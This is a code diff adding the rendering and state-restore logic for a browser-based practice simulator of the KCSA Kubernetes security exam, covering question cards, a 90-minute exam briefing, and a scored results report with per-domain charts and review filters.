+            `<span class="mono-label">Question ` + (q.id < 10 ? `0` + q.id : q.id) + ` of 60</span>` +
+            `<span class="domain-tag">` + dom.id + `. ` + escapeHtml(dom.name) + ` (` + dom.weight + `%)</span>` +
+            statusBadge +
+          `</div>` +
+          `<button type="button" class="flag-btn` + (isFlagged ? ` is-flagged` : ``) + `" onclick="toggleFlag(` + q.id + `)">` +
+            (isFlagged ? `Flagged` : `Flag`) +
+          `</button>` +
+        `</div>` +
+        `<p class="question-stem">` + q.stem + `</p>` +
+        codeHtml +
+        `<div class="options-list" role="group" aria-label="Answer Options">` + optionsHtml + `</div>` +
+        explanationHtml +
+        `<div class="question-footer">` +
+          `<button type="button" class="btn btn-secondary"` + prevDisabled + ` onclick="stepQuestion(-1)">← Previous</button>` +
+          rightFooterHtml +
+        `</div>` +
+      `</div>`;
+    }
+
+    function renderExamBriefing() {
+      let rows = ``;
+      for (let i = 0; i < DOMAINS.length; i++) {
+        const dom = DOMAINS[i];
+        rows += `<div class="briefing-tile">` +
+          `<span class="mono-label">Domain ` + dom.id + ` · ` + dom.weight + `%</span>` +
+          `<strong>` + escapeHtml(dom.name) + `</strong>` +
+          `<span class="helper-text">` + dom.count + ` multiple-choice items</span>` +
+        `</div>`;
+      }
+
+      return `<div class="briefing-panel">` +
+        `<div class="question-topbar">` +
+          `<span class="mono-label">Exam Mode Simulation</span>` +
+          `<span class="domain-tag">90 Minutes · 60 Questions · Deferred Grading</span>` +
+        `</div>` +
+        `<h2 class="section-heading">Simulated Linux Foundation KCSA Exam</h2>` +
+        `<p class="helper-text">This mode mirrors the official proctored test flow. Answer all 60 questions within the 90-minute countdown, flag uncertain items for review using the right-hand Question Matrix, and view your full score report and explanations only after submitting the entire exam.</p>` +
+        `<div class="briefing-grid">` + rows + `</div>` +
+        `<div class="question-footer">` +
+          `<span class="helper-text">Practice benchmark: 75% (45 / 60 correct). You can navigate freely between questions before submitting.</span>` +
+          `<button type="button" class="btn btn-primary" onclick="startExam()">Begin 90-Minute Exam →</button>` +
+        `</div>` +
+      `</div>`;
+    }
+
+    function renderExamResults() {
+      const answers = appState.exam.answers;
+      const flagged = appState.exam.flagged;
+      let totalCorrect = 0;
+      let totalAnswered = 0;
+      for (let i = 0; i < QUESTIONS.length; i++) {
+        const q = QUESTIONS[i];
+        if (typeof answers[q.id] === `number`) {
+          totalAnswered += 1;
+          if (answers[q.id] === q.answer) totalCorrect += 1;
+        }
+      }
+      const pct = Math.round((totalCorrect / QUESTIONS.length) * 100);
+      const passed = pct >= PASS_BENCHMARK;
+      const elapsedSec = Math.max(0, EXAM_DURATION_SEC - appState.exam.remainingSeconds);
+
+      let chartHtml = ``;
+      for (let d = 0; d < DOMAINS.length; d++) {
+        const dom = DOMAINS[d];
+        let dCorrect = 0;
+        for (let j = 0; j < QUESTIONS.length; j++) {
+          const q = QUESTIONS[j];
+          if (q.domain === dom.id && answers[q.id] === q.answer) dCorrect += 1;
+        }
+        const dPct = Math.round((dCorrect / dom.count) * 100);
+        const barCls = dPct >= PASS_BENCHMARK ? `is-pass` : (dPct < 60 ? `is-low` : ``);
+        chartHtml += `<div class="chart-row">` +
+          `<div><strong>` + dom.id + `. ` + escapeHtml(dom.short) + `</strong> <span class="mono-label">(` + dom.weight + `%)</span></div>` +
+          `<div class="chart-bar-track"><div class="chart-bar-fill ` + barCls + `" style="width:` + dPct + `%;"></div></div>` +
+          `<div class="mono-label" style="text-align:right; color:var(--on-surface);">` + dCorrect + `/` + dom.count + ` (` + dPct + `%)</div>` +
+        `</div>`;
+      }
+
+      const rf = appState.exam.reviewFilter;
+      let reviewHtml = ``;
+      let shownCount = 0;
+      for (let k = 0; k < QUESTIONS.length; k++) {
+        const q = QUESTIONS[k];
+        const chosen = answers[q.id];
+        const isCorrect = chosen === q.answer;
+        const isFlagged = Boolean(flagged[q.id]);
+        if (rf === `incorrect` && isCorrect) continue;
+        if (rf === `flagged` && !isFlagged) continue;
+        shownCount += 1;
+        const dom = getDomainMeta(q.domain);
+        const chosenText = typeof chosen === `number`
+          ? (LETTERS[chosen] + `. ` + q.options[chosen])
+          : `Unanswered`;
+        const correctText = LETTERS[q.answer] + `. ` + q.options[q.answer];
+
+        reviewHtml += `<article class="review-card ` + (isCorrect ? `is-correct` : `is-incorrect`) + `">` +
+          `<div class="question-topbar">` +
+            `<div class="question-meta-left">` +
+              `<span class="mono-label">Question ` + q.id + `</span>` +
+              `<span class="domain-tag">` + dom.id + `. ` + escapeHtml(dom.short) + `</span>` +
+              `<span class="status-tag ` + (isCorrect ? `is-correct` : `is-incorrect`) + `">` + (isCorrect ? `Correct` : `Incorrect`) + `</span>` +
+              (isFlagged ? `<span class="status-tag">Flagged</span>` : ``) +
+            `</div>` +
+          `</div>` +
+          `<p class="question-stem">` + q.stem + `</p>` +
+          `<div class="helper-text" style="color:var(--on-surface);"><strong>Your answer:</strong> ` + chosenText + `</div>` +
+          (!isCorrect ? `<div class="helper-text" style="color:var(--positive);"><strong>Correct answer:</strong> ` + correctText + `</div>` : ``) +
+          `<p class="explanation-body">` + q.explanation + `</p>` +
+        `</article>`;
+      }
+
+      if (shownCount === 0) {
+        reviewHtml = `<div class="inline-msg">No questions match this filter (` + escapeHtml(rf) + `). Switch to "All 60" to inspect the full exam.</div>`;
+      }
+
+      return `<div class="results-panel">` +
+        `<div class="verdict-banner ` + (passed ? `is-pass` : `is-review`) + `">` +
+          `<div style="display:grid; gap:var(--space-xs);">` +
+            `<span class="mono-label">Final Exam Report · Time Used ` + formatTime(elapsedSec) + `</span>` +
+            `<h2 class="section-heading">` + (passed ? `Benchmark Met — Ready for KCSA` : `Additional Domain Review Recommended`) + `</h2>` +
+            `<p class="helper-text">Answered ` + totalAnswered + ` of 60 questions. Practice benchmark target is ` + PASS_BENCHMARK + `% (45 / 60).</p>` +
+          `</div>` +
+          `<div style="text-align:right;">` +
+            `<div class="kpi-value ` + (passed ? `is-positive` : `is-error`) + `" style="font-size:2.25rem;">` + totalCorrect + ` / 60</div>` +
+            `<div class="mono-label">` + pct + `% Overall Score</div>` +
+          `</div>` +
+        `</div>` +
+
+        `<div style="display:grid; gap:var(--space-sm);">` +
+          `<span class="mono-label">Domain Performance Breakdown</span>` +
+          `<div class="domain-chart">` + chartHtml + `</div>` +
+        `</div>` +
+
+        `<div class="question-topbar">` +
+          `<h3 class="section-heading" style="font-size:1.125rem;">Question-by-Question Review (` + shownCount + `)</h3>` +
+          `<div class="nav-actions">` +
+            `<button type="button" class="btn ` + (rf === `all` ? `btn-primary` : `btn-secondary`) + `" onclick="setReviewFilter('all')">All 60</button>` +
+            `<button type="button" class="btn ` + (rf === `incorrect` ? `btn-primary` : `btn-secondary`) + `" onclick="setReviewFilter('incorrect')">Incorrect (` + (60 - totalCorrect) + `)</button>` +
+            `<button type="button" class="btn ` + (rf === `flagged` ? `btn-primary` : `btn-secondary`) + `" onclick="setReviewFilter('flagged')">Flagged (` + Object.keys(flagged).length + `)</button>` +
+          `</div>` +
+        `</div>` +
+
+        `<div class="review-list">` + reviewHtml + `</div>` +
+      `</div>`;
+    }
+
+    function renderMainStage() {
+      const stage = document.getElementById(`main-stage`);
+      if (!stage) return;
+
+      if (appState.mode === `study`) {
+        stage.innerHTML = renderQuestionCard(appState.study.currentIndex, true);
+      } else if (!appState.exam.started) {
+        stage.innerHTML = renderExamBriefing();
+      } else if (appState.exam.submitted) {
+        stage.innerHTML = renderExamResults();
+      } else {
+        stage.innerHTML = renderQuestionCard(appState.exam.currentIndex, false);
+      }
+    }
+
+    function renderAll() {
+      updateKpis();
+      renderSidebar();
+      renderMainStage();
+    }
+
+    async function initApp() {
+      if (window.notebookAppApi && typeof window.notebookAppApi.getAppState === `function`) {
+        try {
+          const saved = await window.notebookAppApi.getAppState();
+          if (saved && typeof saved === `object`) {
+            if (saved.mode === `study` || saved.mode === `exam`) appState.mode = saved.mode;
+            if (saved.study && typeof saved.study === `object`) {
+              appState.study.currentIndex = Number(saved.study.currentIndex) || 0;
+              appState.study.answers = saved.study.answers || {};
+              appState.study.flagged = saved.study.flagged || {};
+              appState.study.domainFilter = saved.study.domainFilter || `all`;
+            }
+            if (saved.exam && typeof saved.exam === `object`) {
+              appState.exam.started = Boolean(saved.exam.started);
+              appState.exam.submitted = Boolean(saved.exam.submitted);
+              appState.exam.currentIndex = Number(saved.exam.currentIndex) || 0;
+              appState.exam.answers = saved.exam.answers || {};
+              appState.exam.flagged = saved.exam.flagged || {};
+              appState.exam.remainingSeconds = typeof saved.exam.remainingSeconds === `number`
+                ? saved.exam.remainingSeconds
+                : EXAM_DURATION_SEC;
+              appState.exam.reviewFilter = saved.exam.reviewFilter || `all`;
+            }
+          }
+        } catch (err) {
+          // Proceed with clean default state
+        }
+      }
+
+      const studyTab = document.getElementById(`tab-study`);
+      const examTab = document.getElementById(`tab-exam`);
+      if (studyTab) studyTab.classList.toggle(`is-active`, appState.mode === `study`);
+      if (examTab) examTab.classList.toggle(`is-active`, appState.mode === `exam`);
+
+      const filterEl = document.getElementById(`domain-filter`);
+      if (filterEl) filterEl.value = appState.study.domainFilter;
+
+      renderAll();
+      if (appState.mode === `exam` && appState.exam.started && !appState.exam.submitted) {
+        startExamTimer();
+      }
+
+      if (window.notebookAppApi && typeof window.notebookAppApi.notifyAppReady === `function`) {
+        window.notebookAppApi.notifyAppReady();
+      }
+    }
+
+    initApp();
+  </script>
+</body>
+</html>
